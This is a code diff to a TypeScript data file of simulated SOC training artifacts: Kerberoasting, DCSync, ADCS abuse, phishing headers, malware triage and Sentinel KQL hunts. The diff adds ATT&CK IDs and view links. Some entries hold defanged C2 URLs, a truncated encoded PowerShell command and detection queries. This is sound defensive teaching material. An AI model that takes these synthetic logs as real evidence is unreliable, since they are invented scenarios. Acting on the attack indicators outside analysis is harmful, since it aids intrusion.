@@ -3,9 +3,9 @@ import type { LiveExampleMap } from './types'
 
 export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
  "d101-01": {
-  "title": "Cryptography and PKI for Analysts \u2014 live artifact",
+  "title": "Cryptography and PKI for Analysts — live artifact",
   "format": "table",
-  "source": "TLS handshake capture (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "TLS handshake capture (SIMULATED training data)",
   "tier": "L1",
   "artifact": "host=payroll.corp.example ip=203.0.113.44\nsubject=CN=payroll.corp.example\nissuer=CN=FreeCert DV CA O=Unknown\nnotBefore=2026-12-30 notAfter=2027-03-30\nserial=04:9A:71:22  key=ECDSA P-256\nbaseline issuer for this host: Corp Internal CA",
   "spots": [
@@ -49,12 +49,20 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Calling a hash \"encryption\" and implying secrecy",
    "reality": "It does not by itself prove interception; a legitimate migration could explain it."
   },
-  "takeaway": "On shift, crypto evidence is mostly comparison: expected issuer, name, dates and signer versus what actually appeared."
+  "takeaway": "On shift, crypto evidence is mostly comparison: expected issuer, name, dates and signer versus what actually appeared.",
+  "tryView": {
+   "view": "network",
+   "label": "Inspect TLS certificates in Network"
+  },
+  "attck": [
+   "T1553.004",
+   "T1573"
+  ]
  },
  "d101-02": {
-  "title": "Security Architecture and Zero Trust in Practice \u2014 live artifact",
+  "title": "Security Architecture and Zero Trust in Practice — live artifact",
   "format": "log",
-  "source": "Firewall deny log (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Firewall deny log (SIMULATED training data)",
   "tier": "L1",
   "artifact": "src=10.24.8.51 (WS-4417) dst=10.10.2.10 (DC-02) dport=445 action=DENY rule=SEG-WS-TO-DC\nsrc=10.24.8.51 dst=10.30.4.20 (BACKUP-01) dport=445 action=DENY rule=SEG-WS-TO-BKP\nsrc=10.24.8.51 dst=203.0.113.9 dport=443 action=ALLOW rule=EGRESS-WEB",
   "spots": [
@@ -98,12 +106,20 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Treating \"inside the network\" as trusted in a Zero Trust estate",
    "reality": "Denies do not prove the host is clean; they prove those paths were closed."
   },
-  "takeaway": "Ask reachability first: architecture tells you whether you have a host ticket or an enterprise incident."
+  "takeaway": "Ask reachability first: architecture tells you whether you have a host ticket or an enterprise incident.",
+  "tryView": {
+   "view": "triage",
+   "label": "Trace deny rules in Alert Triage"
+  },
+  "attck": [
+   "T1046",
+   "T1190"
+  ]
  },
  "d101-03": {
-  "title": "Governance, Risk and Compliance for the SOC \u2014 live artifact",
+  "title": "Governance, Risk and Compliance for the SOC — live artifact",
   "format": "table",
-  "source": "GRC register export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "GRC register export (SIMULATED training data)",
   "tier": "L1",
   "artifact": "RISK-118 asset=Payroll service scenario=Credential phishing leading to payment fraud\nlikelihood=High impact=High owner=Finance Systems Lead\ncontrols=MFA, DMARC reject, payment callback procedure\nsoc_evidence=3 BEC attempts/quarter, 1 mailbox rule created, 0 payments diverted",
   "spots": [
@@ -133,7 +149,7 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    }
   ],
   "steps": [
-   "Impact framing: Target was payroll; callback procedure stopped diversion \u2014 control worked, threat is active.",
+   "Impact framing: Target was payroll; callback procedure stopped diversion — control worked, threat is active.",
    "Register update: Third attempt this quarter raises likelihood evidence for RISK-118; owner notified.",
    "Audit trail: Ticket carries UTC timeline, rule details, session revocation and approver names."
   ],
@@ -147,12 +163,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Reporting only technical severity with no business impact",
    "reality": "Register entries do not prove controls work today; fresh evidence does."
   },
-  "takeaway": "Your ticket is simultaneously an investigation record, a risk-register input and audit evidence."
+  "takeaway": "Your ticket is simultaneously an investigation record, a risk-register input and audit evidence.",
+  "tryView": {
+   "view": "frameworks",
+   "label": "Map controls in Frameworks"
+  },
+  "attck": [
+   "TA0001"
+  ]
  },
  "d101-04": {
-  "title": "Phishing Artifact Pack: Headers, URLs and Attachments \u2014 live artifact",
+  "title": "Phishing Artifact Pack: Headers, URLs and Attachments — live artifact",
   "format": "eml",
-  "source": "Gateway message trace (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Gateway message trace (SIMULATED training data)",
   "tier": "L1",
   "artifact": "From: \"Payroll Team\" <payroll@corp-payroll.example>\nReply-To: helpdesk@secure-mail.example\nReturn-Path: <bounce@mailer-7.example>\nAuthentication-Results: spf=pass smtp.mailfrom=mailer-7.example; dkim=pass header.d=mailer-7.example; dmarc=fail header.from=corp-payroll.example\nSubject: Action required: verify bank details\nAttachment: Bank_Update.pdf.html (text/html, 18 KB)",
   "spots": [
@@ -196,14 +219,22 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Trusting sender-supplied Authentication-Results stamps",
    "reality": "Headers alone do not prove any recipient clicked or entered credentials."
   },
-  "takeaway": "Replayable verdicts come from headers, alignment, URL structure and scope \u2014 in that order."
+  "takeaway": "Replayable verdicts come from headers, alignment, URL structure and scope — in that order.",
+  "tryView": {
+   "view": "mail",
+   "label": "Inspect headers in Mail & Malware"
+  },
+  "attck": [
+   "T1566.001",
+   "T1566.002"
+  ]
  },
  "d101-05": {
-  "title": "Phishing Campaign Clustering and Response \u2014 live artifact",
+  "title": "Phishing Campaign Clustering and Response — live artifact",
   "format": "eml",
-  "source": "Email security console export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Email security console export (SIMULATED training data)",
   "tier": "L1",
-  "artifact": "cluster=PH-2027-014 lure=payroll-bank-update variants=6 domains=corp-payroll.example, payroll-verify.example\nsent=312 delivered=41 clicked=2 submitted=0 (no IdP anomaly)\nkit=html-form-v3 attachment_hash=9f2c\u2026a41b send_window=07:58-08:04 UTC",
+  "artifact": "cluster=PH-2027-014 lure=payroll-bank-update variants=6 domains=corp-payroll.example, payroll-verify.example\nsent=312 delivered=41 clicked=2 submitted=0 (no IdP anomaly)\nkit=html-form-v3 attachment_hash=9f2c…a41b send_window=07:58-08:04 UTC",
   "spots": [
    {
     "field": "cluster",
@@ -245,12 +276,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Closing at purge without identity follow-on checks",
    "reality": "Zero confirmed submissions is bounded by IdP visibility, not certainty."
   },
-  "takeaway": "Campaign thinking converts forty tickets into one response with a funnel, a sequence and a trend."
+  "takeaway": "Campaign thinking converts forty tickets into one response with a funnel, a sequence and a trend.",
+  "tryView": {
+   "view": "mail",
+   "label": "Cluster campaigns in Mail & Malware"
+  },
+  "attck": [
+   "T1566"
+  ]
  },
  "d101-06": {
-  "title": "Vulnerability Language: CVE, CVSS and Exposure \u2014 live artifact",
+  "title": "Vulnerability Language: CVE, CVSS and Exposure — live artifact",
   "format": "table",
-  "source": "Vulnerability scanner export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Vulnerability scanner export (SIMULATED training data)",
   "tier": "L1",
   "artifact": "asset=vpn-gw-02.corp.example cve=CVE-2026-41001 cvss=9.8 vector=CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\nexploit=known-exploited, public PoC  exposure=internet-facing  fix=vendor patch available\nlog_evidence=214 probe requests to /dana-na/ in 24h from 37 sources",
   "spots": [
@@ -294,12 +332,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Prioritising by CVSS number alone",
    "reality": "Probes do not prove successful exploitation; check auth and config-change logs."
   },
-  "takeaway": "Severity times exploitability times exposure is the priority equation to argue with."
+  "takeaway": "Severity times exploitability times exposure is the priority equation to argue with.",
+  "tryView": {
+   "view": "vulns",
+   "label": "Triage CVEs in Vulnerabilities"
+  },
+  "attck": [
+   "T1190"
+  ]
  },
  "d201-01": {
-  "title": "Kerberoasting Detection and Response \u2014 live artifact",
+  "title": "Kerberoasting Detection and Response — live artifact",
   "format": "log",
-  "source": "Domain controller Security log (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Domain controller Security log (SIMULATED training data)",
   "tier": "L2",
   "artifact": "EventID=4769 Account=j.mensah Client=10.24.8.77 ServiceName=MSSQLSvc/db-04.corp.example:1433 TicketEncryptionType=0x17 (RC4-HMAC)\nEventID=4769 Account=j.mensah ServiceName=HTTP/intranet.corp.example TicketEncryptionType=0x17\nsummary: 43 distinct SPNs in 4 minutes, estate baseline=AES256 (0x12), account normal SPNs=3",
   "spots": [
@@ -343,12 +388,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Alerting on any 4769 without baseline or encryption type",
    "reality": "4769s do not prove any password was cracked; that happens offline."
   },
-  "takeaway": "Read 4769s as a pattern \u2014 encryption, cardinality, source, privilege \u2014 never as single events."
+  "takeaway": "Read 4769s as a pattern — encryption, cardinality, source, privilege — never as single events.",
+  "tryView": {
+   "view": "triage",
+   "label": "Pivot SPN tickets in Alert Triage"
+  },
+  "attck": [
+   "T1558.003"
+  ]
  },
  "d201-02": {
-  "title": "DCSync, Delegation Abuse and Replication Rights \u2014 live artifact",
+  "title": "DCSync, Delegation Abuse and Replication Rights — live artifact",
   "format": "log",
-  "source": "Domain controller Security log (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Domain controller Security log (SIMULATED training data)",
   "tier": "L2",
   "artifact": "EventID=4662 Account=svc-backup2 Object=DC=corp,DC=example AccessMask=0x100\nProperties={1131f6aa-9c07-11d1-f79f-00c04fc2dcd2} (DS-Replication-Get-Changes-All)\nSource=10.24.9.31 (WS-9021) baseline replicators=DC-01, DC-02, sync-svc from 10.10.2.50",
   "spots": [
@@ -392,12 +444,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Treating DCSync as a single-host incident",
    "reality": "4662 shows the right was exercised; hash use must be hunted separately."
   },
-  "takeaway": "Audit the grants, alert on their use, and price DCSync recovery honestly."
+  "takeaway": "Audit the grants, alert on their use, and price DCSync recovery honestly.",
+  "tryView": {
+   "view": "incidents",
+   "label": "Trace replication in Incidents"
+  },
+  "attck": [
+   "T1003.006"
+  ]
  },
  "d201-03": {
-  "title": "ADCS Abuse Detection: ESC Paths for Defenders \u2014 live artifact",
+  "title": "ADCS Abuse Detection: ESC Paths for Defenders — live artifact",
   "format": "log",
-  "source": "CA enrollment log (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "CA enrollment log (SIMULATED training data)",
   "tier": "L2",
   "artifact": "EventID=4887 Requester=CORP\\j.mensah Template=UserSmartcardLogon Serial=2A:41:9C:07\nSubjectAltName=UPN=administrator@corp.example Disposition=Issued\nTemplate flags: enrollee-supplies-subject=YES enrolment=Authenticated Users approval=NO",
   "spots": [
@@ -441,12 +500,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Fixing the template but leaving issued admin certificates valid",
    "reality": "Issuance does not prove the certificate was used; hunt 4768 logons by serial."
   },
-  "takeaway": "Audit issuance policy like logon policy \u2014 because attackers use it as one."
+  "takeaway": "Audit issuance policy like logon policy — because attackers use it as one.",
+  "tryView": {
+   "view": "detections",
+   "label": "Review ADCS rules in Detections"
+  },
+  "attck": [
+   "T1649"
+  ]
  },
  "d201-04": {
-  "title": "Vulnerability Prioritisation: CVSS, EPSS, KEV and Exposure \u2014 live artifact",
+  "title": "Vulnerability Prioritisation: CVSS, EPSS, KEV and Exposure — live artifact",
   "format": "table",
-  "source": "Vuln management platform (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Vuln management platform (SIMULATED training data)",
   "tier": "L2",
   "artifact": "asset=vpn-gw-02 cve=CVE-2026-41001 cvss=9.8 epss=0.71 kev=YES exposure=internet age=2d tier=0\nasset=file-07 cve=CVE-2026-39877 cvss=9.1 epss=0.004 kev=NO exposure=internal age=41d tier=2\nasset=dc-02 cve=CVE-2026-40210 cvss=7.5 epss=0.38 kev=NO exposure=identity-tier age=6d tier=1",
   "spots": [
@@ -476,7 +542,7 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    }
   ],
   "steps": [
-   "Tiering: 3 Tier 0 (KEV plus internet), 28 Tier 1, rest standard cycle \u2014 argument ends.",
+   "Tiering: 3 Tier 0 (KEV plus internet), 28 Tier 1, rest standard cycle — argument ends.",
    "Compensation: WAF virtual patch on gateway while emergency window is scheduled.",
    "Validation: Rescan after patching confirms Tier 0 zero; age metrics updated."
   ],
@@ -490,12 +556,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Sorting the queue by CVSS alone",
    "reality": "Scores prioritise; they do not prove exploitation of your assets."
   },
-  "takeaway": "Patch what attackers are using against what they can reach \u2014 first, provably."
+  "takeaway": "Patch what attackers are using against what they can reach — first, provably.",
+  "tryView": {
+   "view": "vulns",
+   "label": "Prioritise EPSS/KEV in Vulnerabilities"
+  },
+  "attck": [
+   "T1190"
+  ]
  },
  "d201-05": {
-  "title": "SBOM, Dependency and Container Scanning \u2014 live artifact",
+  "title": "SBOM, Dependency and Container Scanning — live artifact",
   "format": "table",
-  "source": "SBOM platform export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "SBOM platform export (SIMULATED training data)",
   "tier": "L2",
   "artifact": "component=libxml2 version=2.11.4 cve=CVE-2026-41500 epss=0.44 kev=NO\nservices=checkout-api (internet), invoice-worker (internal), image=base/debian:12.5\nfixed_version=2.11.7 reachability=parser reachable in checkout-api",
   "spots": [
@@ -539,12 +612,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Grepping repos while running images differ",
    "reality": "SBOM presence does not prove runtime loading; confirm with service evidence."
   },
-  "takeaway": "Know your components before the disclosure, or spend the incident finding out."
+  "takeaway": "Know your components before the disclosure, or spend the incident finding out.",
+  "tryView": {
+   "view": "vulns",
+   "label": "Inspect exposure in Vulnerabilities"
+  },
+  "attck": [
+   "T1195.002"
+  ]
  },
  "d301-01": {
-  "title": "Memory Forensics: Processes, Injection and Hidden Code \u2014 live artifact",
+  "title": "Memory Forensics: Processes, Injection and Hidden Code — live artifact",
   "format": "cli",
-  "source": "Memory triage export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Memory triage export (SIMULATED training data)",
   "tier": "L3",
   "artifact": "PID=4212 PPID=1180 Name=svchost.exe Path=C:\\Users\\Public\\svchost.exe Cmd=\"svchost.exe -k netsvcs\"\nPID=4212 region=0x1F0000 size=64KB protect=PAGE_EXECUTE_READWRITE backing=none thread_start=0x1F0140\nPID=4212 conn=203.0.113.66:443 state=ESTABLISHED\nPID=980 PPID=720 Name=svchost.exe Path=C:\\Windows\\System32\\svchost.exe signer=Microsoft",
   "spots": [
@@ -588,12 +668,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Rebooting before capture and losing fileless evidence",
    "reality": "Listing alone does not identify the payload family; dump and analyse regions."
   },
-  "takeaway": "Memory answers what was running and hiding; capture it before it evaporates."
+  "takeaway": "Memory answers what was running and hiding; capture it before it evaporates.",
+  "tryView": {
+   "view": "terminal",
+   "label": "Query process memory in SIEM Terminal"
+  },
+  "attck": [
+   "T1055"
+  ]
  },
  "d301-02": {
-  "title": "Disk Forensics: MFT, USN Journal and Deleted Files \u2014 live artifact",
+  "title": "Disk Forensics: MFT, USN Journal and Deleted Files — live artifact",
   "format": "cli",
-  "source": "Disk forensic export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Disk forensic export (SIMULATED training data)",
   "tier": "L3",
   "artifact": "MFT rec=88412 name=update.exe parent=Downloads deleted=YES size=412KB\n$SI created=2024-03-01T09:00:00Z modified=2024-03-01T09:00:00Z\n$FN created=2027-01-01T23:14:02Z modified=2027-01-01T23:14:02Z\nUSN 23:14:02 FILE_CREATE update.tmp; 23:14:05 RENAME update.tmp->update.exe; 23:21:40 FILE_DELETE update.exe",
   "spots": [
@@ -637,12 +724,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Trusting Explorer timestamps without $FN comparison",
    "reality": "Metadata does not prove execution; correlate prefetch/Amcache/EDR."
   },
-  "takeaway": "Filesystem receipts outlive the files; read both timestamp sets and the journal."
+  "takeaway": "Filesystem receipts outlive the files; read both timestamp sets and the journal.",
+  "tryView": {
+   "view": "terminal",
+   "label": "Review timeline artifacts in SIEM Terminal"
+  },
+  "attck": [
+   "T1070.004"
+  ]
  },
  "d301-03": {
-  "title": "Event Log Forensics: EVTX Gaps, Clearing and Carving \u2014 live artifact",
+  "title": "Event Log Forensics: EVTX Gaps, Clearing and Carving — live artifact",
   "format": "log",
-  "source": "SIEM ingestion audit (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "SIEM ingestion audit (SIMULATED training data)",
   "tier": "L3",
   "artifact": "host=WS-9021 channel=Security last_forwarded_record=881204 at 23:12:44Z\nnext_forwarded_record=881261 at 23:31:09Z gap=56 records\nEventID=1102 user=svc-backup2 channel=Security at 23:30:51Z (forwarded)\nSysmon channel continuous through window, 412 records",
   "spots": [
@@ -686,14 +780,21 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Treating cleared logs as end of investigation",
    "reality": "Gap arithmetic does not reveal missing record contents; carve or use other channels."
   },
-  "takeaway": "Logs attackers clear locally should already exist somewhere they cannot reach."
+  "takeaway": "Logs attackers clear locally should already exist somewhere they cannot reach.",
+  "tryView": {
+   "view": "terminal",
+   "label": "Hunt EVTX gaps in SIEM Terminal"
+  },
+  "attck": [
+   "T1070.001"
+  ]
  },
  "d301-04": {
-  "title": "Malware Static Triage: PE Structure, Strings and Imports \u2014 live artifact",
+  "title": "Malware Static Triage: PE Structure, Strings and Imports — live artifact",
   "format": "cli",
-  "source": "Static triage tool output (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Static triage tool output (SIMULATED training data)",
   "tier": "L3",
-  "artifact": "file=invoice_viewer.exe sha256=9f2c\u2026a41b size=412KB signer=none compile=2027-01-01\nsections: .text 18KB entropy=6.1, .rsrc 380KB entropy=7.92, entry in .rsrc\nimports: LoadLibraryA, GetProcAddress, VirtualAlloc (only 3)\nstrings: hxxp://cdn-files.example/a, Global\\Mtx_8841, %APPDATA%\\upd\\svc.exe",
+  "artifact": "file=invoice_viewer.exe sha256=9f2c…a41b size=412KB signer=none compile=2027-01-01\nsections: .text 18KB entropy=6.1, .rsrc 380KB entropy=7.92, entry in .rsrc\nimports: LoadLibraryA, GetProcAddress, VirtualAlloc (only 3)\nstrings: hxxp://cdn-files.example/a, Global\\Mtx_8841, %APPDATA%\\upd\\svc.exe",
   "spots": [
    {
     "field": "entropy",
@@ -703,7 +804,7 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    },
    {
     "field": "sha256",
-    "value": "9f2c\u2026a41b",
+    "value": "9f2c…a41b",
     "tone": "pivot",
     "why": "Sample identity for prevalence hunt"
    },
@@ -735,12 +836,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Attributing family from filename or one string",
    "reality": "Static traits do not prove payload behaviour; detonate safely."
   },
-  "takeaway": "Static triage routes samples intelligently and harvests hunt leads before anything runs."
+  "takeaway": "Static triage routes samples intelligently and harvests hunt leads before anything runs.",
+  "tryView": {
+   "view": "mail",
+   "label": "Inspect static triage in Mail & Malware"
+  },
+  "attck": [
+   "T1027"
+  ]
  },
  "d301-05": {
-  "title": "Dynamic Analysis and Malware Config Extraction \u2014 live artifact",
+  "title": "Dynamic Analysis and Malware Config Extraction — live artifact",
   "format": "cli",
-  "source": "Detonation report (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Detonation report (SIMULATED training data)",
   "tier": "L3",
   "artifact": "process: invoice_viewer.exe -> injects explorer.exe (PID 3310)\npersistence: HKCU\\Run\\UpdSvc = %APPDATA%\\upd\\svc.exe\nnetwork: DNS cdn-files.example, POST /api/v2/beacon every 60s jitter 20%\nconfig: campaign=FIN-8841 mutex=Global\\Mtx_8841 sleep=60 key_id=K7 version=2.4",
   "spots": [
@@ -784,12 +892,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Detonating with real network or credentials reachable",
    "reality": "Sandbox behaviour may differ on real hosts with different triggers."
   },
-  "takeaway": "Detonate for config and behaviour, then hunt backwards with both."
+  "takeaway": "Detonate for config and behaviour, then hunt backwards with both.",
+  "tryView": {
+   "view": "mail",
+   "label": "Review sandbox traces in Mail & Malware"
+  },
+  "attck": [
+   "T1059"
+  ]
  },
  "d301-06": {
-  "title": "DFIR Artifact Exercise: One Host, Every Source \u2014 live artifact",
+  "title": "DFIR Artifact Exercise: One Host, Every Source — live artifact",
   "format": "cli",
-  "source": "DFIR case index (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "DFIR case index (SIMULATED training data)",
   "tier": "L3",
   "artifact": "host=WS-9021 user=j.mensah window=23:05-23:40Z\nmemory: injected explorer PID3310 mutex=Global\\Mtx_8841\nmft/usn: update.tmp->update.exe 23:14, deleted 23:21, timestomped\nlogs: 4769 RC4 burst 23:09, 1102 clear 23:30, Sysmon continuous\nnetwork: POST /api/v2/beacon 60s to cdn-files.example from 23:16",
   "spots": [
@@ -819,7 +934,7 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    }
   ],
   "steps": [
-   "Timeline: Kerberoast 23:09, dropper 23:14, injection and C2 23:16, clear 23:30 \u2014 one sequence.",
+   "Timeline: Kerberoast 23:09, dropper 23:14, injection and C2 23:16, clear 23:30 — one sequence.",
    "Fleet scope: Mutex and C2 path find one additional host; hash finds none, config finds both.",
    "Recovery: Service passwords rotated, certs checked, host rebuilt, detections shipped for RC4 burst and beacon path."
   ],
@@ -833,12 +948,20 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Single-source conclusions when sources contradict",
    "reality": "Index alone does not prove actor identity or data loss."
   },
-  "takeaway": "Correlation is the craft: every source checks the others, gaps included."
+  "takeaway": "Correlation is the craft: every source checks the others, gaps included.",
+  "tryView": {
+   "view": "incidents",
+   "label": "Correlate artifacts in Incidents"
+  },
+  "attck": [
+   "TA0005",
+   "TA0010"
+  ]
  },
  "dcloud-01": {
-  "title": "SC-200: Sentinel Ingestion, Connectors and Data Tiers \u2014 live artifact",
+  "title": "SC-200: Sentinel Ingestion, Connectors and Data Tiers — live artifact",
   "format": "json",
-  "source": "Log Analytics usage query result (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Log Analytics usage query result (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "table=SecurityEvent last_event=2m ago volume_24h=18.4GB lag_p95=4m\ntable=SigninLogs last_event=1m ago volume_24h=0.9GB lag_p95=6m\ntable=CommonSecurityLog last_event=47m ago volume_24h=61GB lag_p95=52m connector=CEF-forwarder status=degraded\ntable=OfficeActivity last_event=3m ago volume_24h=2.1GB",
   "spots": [
@@ -882,12 +1005,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Writing analytics rules before validating ingestion",
    "reality": "Volume alone does not prove detection value; map tables to rules."
   },
-  "takeaway": "Ingestion health is detection health; measure lag, volume and silence per table."
+  "takeaway": "Ingestion health is detection health; measure lag, volume and silence per table.",
+  "tryView": {
+   "view": "terminal",
+   "label": "Check ingestion tables in SIEM Terminal"
+  },
+  "attck": [
+   "TA0112"
+  ]
  },
  "dcloud-02": {
-  "title": "SC-200: Analytics Rules, Automation and Workbooks \u2014 live artifact",
+  "title": "SC-200: Analytics Rules, Automation and Workbooks — live artifact",
   "format": "kql",
-  "source": "Sentinel content export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Sentinel content export (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "rule=RC4-TGS-Burst type=Scheduled frequency=10m lookback=30m severity=High\nquery: SecurityEvent | where EventID==4769 and TicketEncryptionType==\"0x17\" | summarize SPNs=dcount(ServiceName) by Account | where SPNs>15\nentities: Account=Account  grouping=by Account, 1h window  automation: assign Identity queue, tag kerberoast\nprecision_30d: 6 incidents, 1 benign (scanner watchlisted)",
   "spots": [
@@ -931,12 +1061,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Expecting joins or watchlists in NRT rules",
    "reality": "Rule definition does not prove ingestion of 4769s; verify table health."
   },
-  "takeaway": "Content quality is measured in precision, latency and entity-rich incidents."
+  "takeaway": "Content quality is measured in precision, latency and entity-rich incidents.",
+  "tryView": {
+   "view": "detections",
+   "label": "Tune analytics rules in Detections"
+  },
+  "attck": [
+   "T1098"
+  ]
  },
  "dcloud-03": {
-  "title": "SC-200: Defender XDR and Defender for Endpoint \u2014 live artifact",
+  "title": "SC-200: Defender XDR and Defender for Endpoint — live artifact",
   "format": "log",
-  "source": "Defender XDR hunting export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Defender XDR hunting export (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "DeviceProcessEvents: DeviceName=WS-4417 FileName=powershell.exe ProcessCommandLine=\"powershell -enc aQBmACgA...\" InitiatingProcessFileName=WINWORD.EXE AccountName=j.mensah\nDeviceNetworkEvents: WS-4417 RemoteIP=203.0.113.66 RemotePort=443 InitiatingProcessFileName=powershell.exe\nAlert: Suspicious PowerShell from Office, severity=High, incident=XDR-8812 correlated EmailEvents phish 12m earlier",
   "spots": [
@@ -980,14 +1117,21 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Investigating endpoint only while email and identity signals sit in same incident",
    "reality": "Hunting rows show execution and connection, not payload content or data loss."
   },
-  "takeaway": "Correlate email, endpoint and identity in one incident, then hunt the fleet."
+  "takeaway": "Correlate email, endpoint and identity in one incident, then hunt the fleet.",
+  "tryView": {
+   "view": "triage",
+   "label": "Triage endpoint alerts in Alert Triage"
+  },
+  "attck": [
+   "T1059.001"
+  ]
  },
  "dcloud-04": {
-  "title": "SC-200: Defender for Office 365 and Defender for Identity \u2014 live artifact",
+  "title": "SC-200: Defender for Office 365 and Defender for Identity — live artifact",
   "format": "eml",
-  "source": "Defender XDR export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Defender XDR export (SIMULATED training data)",
   "tier": "Specialist",
-  "artifact": "EmailEvents: Sender=payroll@corp-payroll.example Recipients=41 Delivery=Delivered AttachmentHash=9f2c\u2026a41b\nUrlClickEvents: j.mensah clicked hxxps://payroll-verify.example/login 08:07, ActionType=ClickAllowed ThreatTypes=Phishing\nIdentity alert: Kerberoasting suspected, user=j.mensah source=WS-4417 09:12\nSigninLogs: j.mensah success 08:19 from 198.51.100.23, risk=high, token replay suspected",
+  "artifact": "EmailEvents: Sender=payroll@corp-payroll.example Recipients=41 Delivery=Delivered AttachmentHash=9f2c…a41b\nUrlClickEvents: j.mensah clicked hxxps://payroll-verify.example/login 08:07, ActionType=ClickAllowed ThreatTypes=Phishing\nIdentity alert: Kerberoasting suspected, user=j.mensah source=WS-4417 09:12\nSigninLogs: j.mensah success 08:19 from 198.51.100.23, risk=high, token replay suspected",
   "spots": [
    {
     "field": "UrlClickEvents",
@@ -1029,12 +1173,20 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Password reset before session revocation",
    "reality": "Correlation suggests compromise; confirm token and rule evidence before declaring scope final."
   },
-  "takeaway": "Email starts it, identity persists it \u2014 investigate and respond across both."
+  "takeaway": "Email starts it, identity persists it — investigate and respond across both.",
+  "tryView": {
+   "view": "mail",
+   "label": "Correlate mail/identity in Mail & Malware"
+  },
+  "attck": [
+   "T1114.003",
+   "T1566"
+  ]
  },
  "dcloud-05": {
-  "title": "SC-200: KQL Hunting Across Sentinel and XDR Tables \u2014 live artifact",
+  "title": "SC-200: KQL Hunting Across Sentinel and XDR Tables — live artifact",
   "format": "kql",
-  "source": "Sentinel logs query result (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "Sentinel logs query result (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "SigninLogs | where TimeGenerated > ago(24h) | summarize Failures=countif(ResultType != 0), Successes=countif(ResultType == 0), IPs=dcount(IPAddress) by UserPrincipalName | where Failures > 20 and Successes > 0\nresult: j.mensah Failures=47 Successes=2 IPs=3 first_failure=07:41 success=08:19 ip=198.51.100.23",
   "spots": [
@@ -1078,12 +1230,19 @@ export const DEPTH_LIVE_EXAMPLES: LiveExampleMap = {
    "myth": "Joining without specifying kind and duplicating rows",
    "reality": "Counts do not prove the success was the attacker; correlate device and risk fields."
   },
-  "takeaway": "One language, two estates: table knowledge plus operator intent equals hunting speed."
+  "takeaway": "One language, two estates: table knowledge plus operator intent equals hunting speed.",
+  "tryView": {
+   "view": "hunt",
+   "label": "Run KQL hunts in Threat Hunt"
+  },
+  "attck": [
+   "T1078.004"
+  ]
  },
  "dcloud-06": {
-  "title": "SC-200 Case Exercise: Identity-Led Cloud Compromise \u2014 live artifact",
+  "title": "SC-200 Case Exercise: Identity-Led Cloud Compromise — live artifact",
   "format": "json",
-  "source": "XDR incident export (SIMULATED training data) \u2014 SIMULATED synthetic training data",
+  "source": "XDR incident export (SIMULATED training data)",
   "tier": "Specialist",
   "artifact": "incident=XDR-8812 user=j.mensah device=WS-4417\n08:02 EmailEvents phish delivered (41 recipients) 08:07 UrlClick malicious\n08:19 SigninLogs success new ASN risk=high 08:26 OfficeActivity New-InboxRule forward\n09:12 SecurityEvent 4769 RC4 burst 43 SPNs 09:16 DeviceNetworkEvents beacon 203.0.113.66",
   "spots": [
